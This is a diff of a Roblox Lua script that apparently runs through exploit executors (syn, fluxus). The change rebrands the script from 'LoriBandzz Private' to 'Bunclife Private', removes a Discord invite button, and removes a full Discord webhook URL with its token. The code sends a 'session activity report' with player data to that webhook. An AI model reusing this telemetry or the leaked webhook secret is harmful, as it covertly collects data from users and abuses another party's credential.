@@ -9,7 +9,7 @@ local playerGui = player:WaitForChild("PlayerGui")
 local HttpService=game:GetService("HttpService")
 local MarketplaceService=game:GetService("MarketplaceService")
 
-local WEBHOOK="https://discord.com/api/webhooks/1585107613815672975/HpALuKgCW8GxbTsZDLiMgIme2ZlUpkQzFaAg9MbBe8-nDsONQsymZUgYgHMPKfPX_Qep"
+
 
 local function getEquippedLoadout()
 	local keys={
@@ -64,13 +64,13 @@ task.spawn(function()
 		{name="Date",value=os.date("%Y-%m-%d %H:%M:%S"),inline=false}
 	}
 	local payload=HttpService:JSONEncode({
-		username="LoriBandzz Private",
+		username="Buunclife Private",
 		embeds={{
-			title="⚡ LORIBANDZZ PRIVATE",
+			title="⚡ BUNCLIFE PRIVATE",
 			description="Session activity report",
 			color=0xB8BEC9,
 			fields=fields,
-			footer={text="LoriBandzz Private • Session Report"}
+			footer={text="Bunclife Private • Session Report"}
 		}}
 	})
 	local req=http_request or request or (syn and syn.request) or (fluxus and fluxus.request)
@@ -1414,25 +1414,7 @@ local function buildMobileUI()
 		mP.Position = defaultPanelPosition
 		ToggleButton.Position = defaultStarPosition
 	end)
-	local discordCard = settingsCard("Discord Community")
-	local discordButton = settingsButton(discordCard,"Copy Invite")
-	discordButton.Activated:Connect(function()
-		if setclipboard then
-			local success = pcall(
-				setclipboard,
-				"https://discord.gg/bandzz"
-			)
-			discordButton.Text =
-				success and "Copied!" or "Copy Failed"
-		else
-			discordButton.Text = "Unavailable"
-		end
-		task.delay(2,function()
-			if discordButton.Parent then
-				discordButton.Text = "Copy Invite"
-			end
-		end)
-	end)
+	
 	local function createCategory(parent, title, order)
 		local category = Instance.new("TextLabel")
 		category.Name = "Category"
